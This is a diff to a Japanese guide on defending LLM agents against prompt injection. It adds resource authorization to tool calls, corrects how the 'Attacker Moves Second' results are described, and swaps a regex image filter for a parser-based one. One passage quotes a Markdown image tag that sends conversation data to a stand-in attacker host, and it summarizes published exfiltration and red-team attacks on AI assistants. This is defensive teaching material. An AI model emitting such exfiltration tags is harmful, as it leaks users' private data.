@@ -316,12 +316,13 @@ def execute_tool(call, user, approve_fn):
     policy = POLICIES.get(call.name)
     if policy is None:                       # 未登録ツールは拒否（deny by default）
         raise PermissionError("unknown tool")
-    if user.role not in policy.allowed_roles:  # 呼び出しユーザーの権限で判定
+    if user.role not in policy.allowed_roles:  # 呼び出しユーザーのロールで判定
         raise PermissionError("role not allowed")
     validate_arguments(call)                 # 引数のスキーマ・範囲検証（Step 5参照）
+    authorize_resource(user, call)           # 認証済みユーザーが対象リソースへアクセス可能か認可
     if policy.needs_approval and not approve_fn(call):  # 人間が「実際の操作内容」を見て承認
         raise PermissionError("approval denied")
-    return run_in_sandbox(call)              # 隔離環境で実行
+    return run_in_sandbox(call, user=user)   # 認証済みユーザーコンテキスト付きで隔離環境にて実行
 ```
 
 承認の流れを図にすると次のとおりです。
@@ -359,7 +360,7 @@ flowchart LR
 
 **重要な事実：防御は「適応型攻撃」で破られやすい**
 
-2025年10月の論文 *The Attacker Moves Second*（OpenAI・Anthropic・Google DeepMind の研究者を含む14名）は、公開済みの**12種類の防御**に対し、最適化・強化学習・探索・人手によるレッドチームを使った適応型攻撃を行い、多くで**攻撃成功率90%超**を示しました。人手のレッドチーム（500名参加の競技形式）は**全防御を突破**しています。教訓は次のとおりです。
+2025年10月の論文 *The Attacker Moves Second*（OpenAI・Anthropic・Google DeepMind の研究者を含む14名）は、公開済みの**12種類の防御**に対し、最適化・強化学習・探索・人手によるレッドチームを使った適応型攻撃を行い、多くで**攻撃成功率90%超**を示しました。人手のレッドチーム（500名参加の競技形式）では、**選定された一部のシナリオと防御**を対象に検証が行われ、その対象防御の突破に成功しています（12種類すべての防御を人手競技で検証したわけではありません）。教訓は次のとおりです。
 
 - 「静的な攻撃例のテストで成功率ほぼ0%」は**安全の証拠にならない**
 - ベンダーの「95%ブロック」のような数字を**鵜呑みにしない**（Willison は、Webアプリのセキュリティで95%は落第点だと批判）
@@ -385,7 +386,7 @@ flowchart LR
 
 | 出力の行き先 | 起こりうる事故 | 対策 |
 |---|---|---|
-| ブラウザ（HTML/Markdown描画） | XSS、**画像URLを使ったデータ持ち出し** | サニタイズ、CSP（Content Security Policy）で画像・リンク先をドメイン許可リスト化 |
+| ブラウザ（HTML/Markdown描画） | XSS、**画像URLを使ったデータ持ち出し**、不正リンク誘導 | サニタイズに加え、描画時のリンク先URLを検証・除去して非信頼ホストへの遷移を防止。画像リクエストの制限には別途 CSP（`img-src` 等）でドメイン許可リストを適用 |
 | データベース | SQLインジェクション | **LLMにSQLを書かせて直接実行しない**。パラメータ化クエリ／定義済みクエリのみ |
 | シェル／OSコマンド | リモートコード実行 | 実行しない。必要なら許可コマンドの固定リスト＋サンドボックス |
 | 他のAPI | 想定外の操作 | JSONスキーマで厳格に検証、許可値のみ受理 |
@@ -397,19 +398,33 @@ flowchart LR
 Embrace The Red の Johann Rehberger は、LLMが出力する Markdown の画像タグ（`![x](https://攻撃者.example/log?data=…)`）を、**ブラウザが自動で取得してしまう**ことで、会話履歴や記憶が攻撃者のサーバーへ送られる手口を、複数の主要アシスタントで繰り返し示しました。2025年8月の「Month of AI Bugs」では、ChatGPT・Codex・Cursor・Devin・Claude Code・GitHub Copilot・Google Jules など多数の製品で、ゼロクリックの持ち出し、任意コード実行、長期記憶への永続化といった問題が公開されています（Cursor の Mermaid 経由の持ち出しは CVE-2025-54132）。
 
 ```python
-# 例：LLM出力のMarkdownから、許可ドメイン以外の画像・リンクを除去する簡易フィルタ
-import re
+# 例：Markdownをパースして参照リンク解決後の画像URLを検証するフィルタ（markdown-it-py）
+# 注意：ブラウザ側での画像リクエスト制御には、これとは別に CSP（img-src）も併用する
 from urllib.parse import urlparse
+from markdown_it import MarkdownIt
 
 ALLOWED_IMAGE_HOSTS = {"cdn.example.com", "charts.example.com"}  # 列挙可能な少数のホストだけ許可
+md = MarkdownIt("commonmark")
 
-MD_IMAGE = re.compile(r"!\[[^\]]*\]\((?P<url>[^)\s]+)[^)]*\)")
+def is_allowed_image_url(url: str) -> bool:
+    parsed = urlparse(url)
+    return parsed.scheme == "https" and (parsed.hostname or "") in ALLOWED_IMAGE_HOSTS
 
-def strip_untrusted_images(markdown: str) -> str:
-    def repl(m):
-        host = urlparse(m.group("url")).hostname or ""
-        return m.group(0) if host in ALLOWED_IMAGE_HOSTS else "[画像は無効化されました]"
-    return MD_IMAGE.sub(repl, markdown)
+def sanitize_markdown_images(markdown: str) -> str:
+    tokens = md.parse(markdown)  # 参照スタイル（![x][ref]）も解決されたトークン木を得る
+    for token in tokens:
+        if token.type != "inline" or not token.children:
+            continue
+        for child in token.children:
+            if child.type == "image":
+                src = child.attrGet("src") or ""
+                if not is_allowed_image_url(src):
+                    child.type = "text"
+                    child.tag = ""
+                    child.attrs = None
+                    child.children = None
+                    child.content = "[画像は無効化されました]"
+    return md.renderer.render(tokens, md.options, {})
 ```
 
 > **補足**：許可リストの落とし穴にも注意が必要です。Rehberger の報告では、許可ドメイン配下の「誰でもログ付きで作れるストレージ」（例：クラウドの公開バケット）が持ち出し経路として悪用されました。**許可ホストは「自社が完全に管理できるもの」に限定**します。
@@ -624,7 +639,7 @@ MCP は便利ですが、「**サーバーが返すものはすべてプロン�
 |---|---|---|
 | **Simon Willison**（Django 共同作者／"prompt injection" 命名者） | **Lethal Trifecta**（私的データ・信頼できない内容・外部通信）を提唱。「LLMベンダーは救ってくれない。三要素の組合せを自分たちで避ける必要がある」。防御製品の「95%ブロック」は落第点だと指摘。CaMeL を「最初の信頼できる緩和策」と評価 | Step 2・4、5章 |
 | **Meta AI**（Agents Rule of Two） | 1セッションで A（信頼できない入力）・B（機密アクセス）・C（状態変更／外部通信）のうち**2つまで**。3つ必要なら人間承認 | Step 2 |
-| **Nicholas Carlini ほか**（*The Attacker Moves Second*） | 12の防御を適応型攻撃で多くが90%超突破、人手レッドチームは全突破。静的テストでは防御を評価できない | Step 4・10 |
+| **Nicholas Carlini ほか**（*The Attacker Moves Second*） | 12の防御を適応型攻撃で多くが90%超突破。人手レッドチーム競技は選定された一部のシナリオ・防御で実施され突破に成功。静的テストでは防御を評価できない | Step 4・10 |
 | **Google DeepMind / ETH Zurich**（CaMeL） | 制御フロー・データフローの分離とケイパビリティで、**証明可能な安全性**を実現（AgentDojo で77%のタスクを解決） | 5章 |
 | **IBM / Invariant Labs / ETH / Google / Microsoft ほか**（設計パターン論文） | 6つの設計パターンで、エージェントの能力を原理的に制限 | 5章 |
 | **OpenAI**（Dane Stuckey ほか） | 「prompt injection は最前線の未解決のセキュリティ問題」「完全には解決されない可能性が高い」。RLで訓練した自動攻撃者でレッドチームを継続 | Step 4・10 |
